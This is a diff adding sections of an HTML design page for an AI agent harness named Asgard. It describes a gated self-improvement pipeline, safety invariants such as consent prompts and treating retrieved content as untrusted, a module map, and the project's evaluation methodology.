+          <tr><td>execution</td><td><span class="m">run</span> at the configured scope, <span class="m">script</span></td></tr>
+          <tr><td>web access</td><td><span class="m">fetch_url</span>; with a Brave key, <span class="m">web_search</span></td></tr>
+        </tbody>
+      </table>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <p class="eyebrow">07 · Self-improvement</p>
+    <div class="col">
+      <h2>It can rewrite itself, and it is not the referee</h2>
+      <p>Asgard keeps a ledger of what it could not do. A gap is recorded from four places and nowhere else: the model's <code>report_gap</code> tool, an attachment that had to be skipped, an auto-loop that ran out of turns with concrete items still missing, and the user pressing the flag on a reply. <code>Improver</code> is a main-process subsystem, not an agent tool — Astro cannot call it.</p>
+    </div>
+
+    <figure>
+      <div class="scroller">
+      <svg viewBox="0 0 760 256" role="img" aria-label="A gap becomes a git worktree snapshot, then a coding agent's edits, then an independent typecheck and test run by the harness itself, and finally a proposal that the user applies as uncommitted changes or dismisses.">
+        <defs>
+          <marker id="a7" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 1 L 10 5 L 0 9 z" fill="currentColor"/>
+          </marker>
+        </defs>
+
+        <rect class="bx" x="8" y="46" width="168" height="52" rx="4"/>
+        <text class="l" x="92" y="68" text-anchor="middle">gap recorded</text>
+        <text class="k dim" x="92" y="85" text-anchor="middle">4 sources, deduped</text>
+
+        <rect class="bx" x="200" y="46" width="168" height="52" rx="4"/>
+        <text class="l" x="284" y="68" text-anchor="middle">worktree from HEAD</text>
+        <text class="k dim" x="284" y="85" text-anchor="middle">+ uncommitted work</text>
+
+        <rect class="bx" x="392" y="46" width="168" height="52" rx="4"/>
+        <text class="l" x="476" y="68" text-anchor="middle">coding agent edits</text>
+        <text class="k dim" x="476" y="85" text-anchor="middle">short command allowlist</text>
+
+        <rect class="bx a" x="584" y="46" width="168" height="52" rx="4"/>
+        <text class="l" x="668" y="68" text-anchor="middle">harness runs the</text>
+        <text class="l" x="668" y="85" text-anchor="middle">typecheck and tests</text>
+
+        <path class="ar" d="M 178 72 L 198 72" marker-end="url(#a7)"/>
+        <path class="ar" d="M 370 72 L 390 72" marker-end="url(#a7)"/>
+        <path class="ar" d="M 562 72 L 582 72" marker-end="url(#a7)"/>
+
+        <path class="ar" d="M 668 100 L 668 136 L 380 136 L 380 160" marker-end="url(#a7)"/>
+
+        <rect class="bx g" x="288" y="162" width="184" height="52" rx="4"/>
+        <text class="l" x="380" y="184" text-anchor="middle">proposal</text>
+        <text class="k dim" x="380" y="201" text-anchor="middle">summary &#183; diffstat &#183; verdict</text>
+
+        <path class="ar" d="M 286 188 L 194 188" marker-end="url(#a7)"/>
+        <rect class="bx" x="8" y="162" width="184" height="52" rx="4"/>
+        <text class="l" x="100" y="184" text-anchor="middle">dismissed</text>
+        <text class="k dim" x="100" y="201" text-anchor="middle">worktree and branch gone</text>
+
+        <path class="ar" d="M 474 188 L 566 188" marker-end="url(#a7)"/>
+        <rect class="bx a" x="568" y="162" width="184" height="52" rx="4"/>
+        <text class="l" x="660" y="184" text-anchor="middle">applied with --3way</text>
+        <text class="k dim" x="660" y="201" text-anchor="middle">uncommitted; you commit</text>
+
+        <text class="k dim" x="8" y="242">open &#8594; working &#8594; proposed &#8594; applied | dismissed | failed</text>
+      </svg>
+      </div>
+      <figcaption>The agent's claim that tests pass is not trusted: the harness runs the typecheck and <span class="m">npm test</span> itself afterwards and records the verdict. The snapshot includes uncommitted changes and untracked files, so the agent works on the code that is actually running.</figcaption>
+    </figure>
+  </section>
+
+  <section>
+    <p class="eyebrow">08 · Invariants</p>
+    <div class="col">
+      <h2>The rules that outrank any single feature</h2>
+      <ul class="rail">
+        <li>
+          <h4>Everything retrieved is data</h4>
+          <p>Tree content, web pages, tool results and search snippets are all untrusted and all labelled as claims. The web fetcher digests a page through a worker against what was asked, so text written to steer a reader arrives as reported speech inside a summary. Rendered markdown skips raw HTML, renders links inert and does not load images.</p>
+        </li>
+        <li>
+          <h4>Consent carries the same three fields, always</h4>
+          <p>Anything that spends money, runs code or reaches off the machine goes through <span class="m">Engine.approve</span>: <span class="m">title</span> (what for), <span class="m">detail</span> (how it will go about it), <span class="m">ifDeclined</span> (what refusing costs). The modal's default button is refusal. Spend is checked <em>before</em> each provider call, because an after-the-fact total is a bill rather than a decision.</p>
+        </li>
+        <li>
+          <h4>Reasoning is never persisted</h4>
+          <p><span class="m">Message.reasoning</span> is display-only and <span class="m">Store.saveSession</span> strips it on write, so no caller can persist it by accident. Cross-model reasoning is exchanged as explicit notes, never as provider thinking blocks, which are model-bound and unshareable.</p>
+        </li>
+        <li>
+          <h4>Big results go sideways</h4>
+          <p>A subagent's full output lands in a sidechain node under <span class="m">/sessions/&lt;date&gt;/&lt;id&gt;/subagents/</span>, and only the result plus that path comes back — a subagent can never inflate the orchestrator's context. A tool result over three times <span class="m">toolOutputTokens</span> is digested against the task rather than truncated.</p>
+        </li>
+        <li>
+          <h4>A thought is an action</h4>
+          <p>Per ReAct (<a href="https://arxiv.org/abs/2210.03629">arXiv:2210.03629</a>), the loop refuses one action per turn that arrives with no text after a prior observation; the observation returned is <span class="m">THOUGHT_REQUIRED</span>. One correction per turn, because repeating it would spend money arguing rather than working. Thinking blocks do not count — they are model-private and never checkable.</p>
+        </li>
+        <li>
+          <h4>Output volume is latency</h4>
+          <p>Measured over this project's own call history, generation runs at 68.5 tokens/second with r=0.998 against wall-clock. <span class="m">hardMaxTokens</span> defaults to 12,000; 32,000 was retired because it turned thinking-heavy turns into eight-minute ones. Do not raise the ceiling to fix an empty answer — that trade was made once.</p>
+        </li>
+      </ul>
+    </div>
+  </section>
+
+  <section>
+    <p class="eyebrow">09 · Module map</p>
+    <div class="col"><h2>Where each thing lives</h2></div>
+    <div class="scroller">
+    <table>
+      <thead><tr><th>Module</th><th>Owns</th></tr></thead>
+      <tbody>
+        <tr><td>engine.ts</td><td>Astro orchestration, context, tool policy, routing, compaction, verification — 4,585 lines</td></tr>
+        <tr><td>store.ts</td><td>the SQLite tree, FTS5, sessions, proposals, the call ledger, the gap ledger</td></tr>
+        <tr><td>providers.ts</td><td>the Anthropic transport and the OpenAI-compatible transport shared by ChatGPT, Gemini and DeepSeek</td></tr>
+        <tr><td>executor.ts</td><td>the only thing that runs anything outside the process; the <span class="m">sandbox-exec</span> profiles</td></tr>
+        <tr><td>script.ts</td><td>programmatic tool calling: a sandboxed child, an fd-3 bridge back to <span class="m">Engine.tool</span>, 90s / 100 calls / 256 KB</td></tr>
+        <tr><td>improve.ts</td><td>the gap ledger's consumer: worktree snapshot, coding agent, independent checks, proposal</td></tr>
+        <tr><td>attachments.ts</td><td>the only filesystem reader; user-initiated and deliberately not a tool</td></tr>
+        <tr><td>web.ts</td><td>fetching, with every redirect hop re-checked against the address filter</td></tr>
+        <tr><td>browserbase.ts</td><td>the alternative fetcher: proxied markdown first, a real CDP session only when that comes back blocked or thin</td></tr>
+        <tr><td>search.ts</td><td>Brave Search; separate from <span class="m">web.ts</span> because searching tells a third party what the user is asking about</td></tr>
+        <tr><td>skills.ts</td><td>front matter, import from the skills folder, the one-line-per-skill prompt index</td></tr>
+        <tr><td>settings.ts</td><td>the safeStorage credential envelope and settings, with retired defaults migrated forward on read</td></tr>
+        <tr><td>evals/</td><td>the measurement harness: a grading contract written before each task runs</td></tr>
+      </tbody>
+    </table>
+    </div>
+  </section>
+
+  <section>
+    <div class="col">
+      <p class="eyebrow">10 · What the numbers can and cannot say</p>
+      <h2>A harness change is a guess until it is measured</h2>
+      <p>The only honest comparison is between two configurations over the same tasks on the same day, which is why every report records the models that actually ran. The grading contract stays out of the prompt: telling the model what it will be graded on inflates the score. Categories are reported separately rather than averaged — retrieval, honesty and agentic tasks are where a harness can move a score, and raw reasoning is where it cannot.</p>
+      <p>Asgard also cannot be compared to a published model leaderboard. Those score a model called directly; a number from here is a model-plus-harness number, and output tokens per second in particular can only fall as orchestration is added. Seconds to a verified answer, cost per task and pass rate per category are the metrics this harness actually controls.</p>
+    </div>
+    <footer>
+      Written from <span class="m">AGENTS.md</span> and the current source at <span class="m">~/Documents/Codex/2026-09-25/asgard</span>. Where this page and the code disagree, the code is right and this page is stale.
+    </footer>
+  </section>
+
+</div>
+</body>
+</html>
